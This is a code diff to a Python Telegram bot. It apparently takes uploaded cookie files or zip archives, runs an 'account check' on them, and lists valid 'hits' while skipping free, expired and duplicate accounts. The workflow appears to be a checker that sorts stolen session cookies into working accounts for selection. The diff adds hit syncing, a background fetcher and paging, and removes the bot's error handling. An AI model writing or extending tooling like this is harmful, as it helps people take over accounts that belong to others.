+        f"• Skipped Free/Exp/Dup: <code>{counts['skipped_free']}/{counts['skipped_expired']}/{counts['skipped_dup']}</code>"
     )
-    if new_hit_ids:
-        tg_edit_message(bot_token, chat_id, status_msg_id, summary + "\n\nSelect a hit below (10/page):", reply_markup=build_hits_selector_keyboard(new_hit_ids, 0, page_size=10))
+    with BOT_CACHE_LOCK:
+        hit_ids = list(BOT_CACHE.keys())
+    if hit_ids:
+        total_pages = (len(hit_ids) - 1) // 10 + 1
+        tg_edit_message(
+            bot_token, chat_id, status_msg_id,
+            summary + f"\n\nShowing Page 1/{total_pages} (10/page):",
+            reply_markup=build_hits_selector_keyboard(hit_ids, 0, page_size=10),
+        )
     else:
         tg_edit_message(bot_token, chat_id, status_msg_id, summary, reply_markup=build_welcome_keyboard())
 
@@ -935,22 +1084,19 @@ def handle_document(token, message):
     work_dir = os.path.join(WORK_DIR, uuid.uuid4().hex[:10])
     safe_makedirs(work_dir)
     local_file = os.path.join(work_dir, os.path.basename(file_name))
-    try:
-        dl = requests.get(f"https://api.telegram.org/file/bot{token}/{file_path}", timeout=60)
-        local_file = safe_write_bytes(local_file, dl.content)
-        source_path = local_file
-        if lower.endswith(".zip"):
-            extract_dir = os.path.join(work_dir, "extracted")
-            safe_makedirs(extract_dir)
-            with zipfile.ZipFile(local_file, "r") as zf:
-                zf.extractall(extract_dir)
-            source_path = extract_dir
-        status_res = tg_api(token, "sendMessage", {"chat_id": chat_id, "text": "⏳ Preparing account check...", "parse_mode": "HTML"})
-        status_msg_id = (status_res.get("result") or {}).get("message_id")
-        threads = max(4, min(32, int(os.environ.get("RENDER_THREADS", "12"))))
-        threading.Thread(target=check_cookies_for_telegram, args=(source_path, token, chat_id, status_msg_id, threads), daemon=True).start()
-    except Exception as exc:
-        tg_api(token, "sendMessage", {"chat_id": chat_id, "text": f"❌ Error: {_escape_html(exc)}", "parse_mode": "HTML"})
+    dl = requests.get(f"https://api.telegram.org/file/bot{token}/{file_path}", timeout=60)
+    local_file = safe_write_bytes(local_file, dl.content)
+    source_path = local_file
+    if lower.endswith(".zip"):
+        extract_dir = os.path.join(work_dir, "extracted")
+        safe_makedirs(extract_dir)
+        with zipfile.ZipFile(local_file, "r") as zf:
+            zf.extractall(extract_dir)
+        source_path = extract_dir
+    status_res = tg_api(token, "sendMessage", {"chat_id": chat_id, "text": "⏳ Preparing account check...", "parse_mode": "HTML"})
+    status_msg_id = (status_res.get("result") or {}).get("message_id")
+    threads = max(4, min(32, int(os.environ.get("RENDER_THREADS", "12"))))
+    threading.Thread(target=check_cookies_for_telegram, args=(source_path, token, chat_id, status_msg_id, threads), daemon=True).start()
 
 def handle_callback(token, cq):
     cq_id = cq["id"]
@@ -963,31 +1109,34 @@ def handle_callback(token, cq):
 
     if data == "menu:home":
         tg_edit_message(token, chat_id, msg_id, build_welcome_message(), reply_markup=build_welcome_keyboard())
+    elif data == "menu:sync":
+        added = sync_hits_from_results_dir()
+        FETCH_TRIGGER_EVENT.set()
+        with BOT_CACHE_LOCK:
+            total = len(BOT_CACHE)
+        tg_edit_message(token, chat_id, msg_id, f"🔄 Synced {added} disk hits (Total: {total}). Background fetch triggered.", reply_markup=build_welcome_keyboard())
     elif data == "menu:clear":
         if not is_admin(user_id):
             tg_api(token, "answerCallbackQuery", {"callback_query_id": cq_id, "text": "Admin only.", "show_alert": True})
             return
         clear_old_bot_cache()
-        tg_edit_message(token, chat_id, msg_id, "🗑️ Old bot hit cache cleared.", reply_markup=build_welcome_keyboard())
-    elif data == "menu:config":
-        if not is_admin(user_id):
-            tg_api(token, "answerCallbackQuery", {"callback_query_id": cq_id, "text": "Admin only.", "show_alert": True})
-            return
-        cfg_preview = json.dumps(USER_SETUP_CONFIG, indent=2)
-        tg_edit_message(token, chat_id, msg_id, f"<b>⚙️ Active Config</b>\n<pre>{_escape_html(cfg_preview[:3500])}</pre>", reply_markup=build_welcome_keyboard())
+        tg_edit_message(token, chat_id, msg_id, "🗑️ Hit cache cleared.", reply_markup=build_welcome_keyboard())
     elif data.startswith("menu:hits:"):
         page = int(data.split(":")[-1] or 0)
         with BOT_CACHE_LOCK:
             hit_ids = list(BOT_CACHE.keys())
         if not hit_ids:
+            sync_hits_from_results_dir()
+            with BOT_CACHE_LOCK:
+                hit_ids = list(BOT_CACHE.keys())
+        if not hit_ids:
             tg_edit_message(token, chat_id, msg_id, "No active hits cached yet.", reply_markup=build_welcome_keyboard())
             return
         total_pages = (len(hit_ids) - 1) // 10 + 1
-        kb = build_hits_selector_keyboard(hit_ids, page=page, page_size=10)
         tg_edit_message(
             token, chat_id, msg_id,
             f"<b>📦 Active Hits ({len(hit_ids)}) — Page {page + 1}/{total_pages}</b>\nSelect an account:",
-            reply_markup=kb,
+            reply_markup=build_hits_selector_keyboard(hit_ids, page=page, page_size=10),
         )
     elif data.startswith("hit:"):
         parts = data.split(":")
@@ -1003,11 +1152,11 @@ def handle_callback(token, cq):
 
 def run_telegram_bot(token):
     create_base_folders()
-    clear_old_bot_cache()
     load_bot_cache()
+    start_background_fetcher()
     register_bot_commands(token)
     offset = 0
-    print(f"Telegram bot started. Storage: {DATA_DIR}")
+    print(f"Bot running. Storage: {DATA_DIR}")
     while True:
         res = tg_api(token, "getUpdates", {"offset": offset, "timeout": 30})
         if not res.get("ok"):
@@ -1020,12 +1169,20 @@ def run_telegram_bot(token):
                 text = (msg.get("text") or "").strip()
                 chat_id = msg["chat"]["id"]
                 if text.startswith("/start"):
-                    clear_old_bot_cache()
                     tg_api(token, "sendMessage", {
                         "chat_id": chat_id,
                         "text": build_welcome_message(),
                         "parse_mode": "HTML",
                         "reply_markup": build_welcome_keyboard(),
+                    })
+                elif text.startswith("/sync"):
+                    added = sync_hits_from_results_dir()
+                    FETCH_TRIGGER_EVENT.set()
+                    with BOT_CACHE_LOCK:
+                        total = len(BOT_CACHE)
+                    tg_api(token, "sendMessage", {
+                        "chat_id": chat_id,
+                        "text": f"🔄 Synced {added} hits from disk (Cached: {total}). Triggered background fetch.",
                     })
                 elif text.startswith("/clearcache"):
                     user_id = (msg.get("from") or {}).get("id")
@@ -1033,10 +1190,14 @@ def run_telegram_bot(token):
                         tg_api(token, "sendMessage", {"chat_id": chat_id, "text": "⛔ Admin only."})
                         continue
                     clear_old_bot_cache()
-                    tg_api(token, "sendMessage", {"chat_id": chat_id, "text": "🗑️ Old bot hit cache removed."})
+                    tg_api(token, "sendMessage", {"chat_id": chat_id, "text": "🗑️ Hit cache removed."})
                 elif text.startswith("/hits"):
                     with BOT_CACHE_LOCK:
                         hit_ids = list(BOT_CACHE.keys())
+                    if not hit_ids:
+                        sync_hits_from_results_dir()
+                        with BOT_CACHE_LOCK:
+                            hit_ids = list(BOT_CACHE.keys())
                     if not hit_ids:
                         tg_api(token, "sendMessage", {"chat_id": chat_id, "text": "No active hits cached yet."})
                     else:
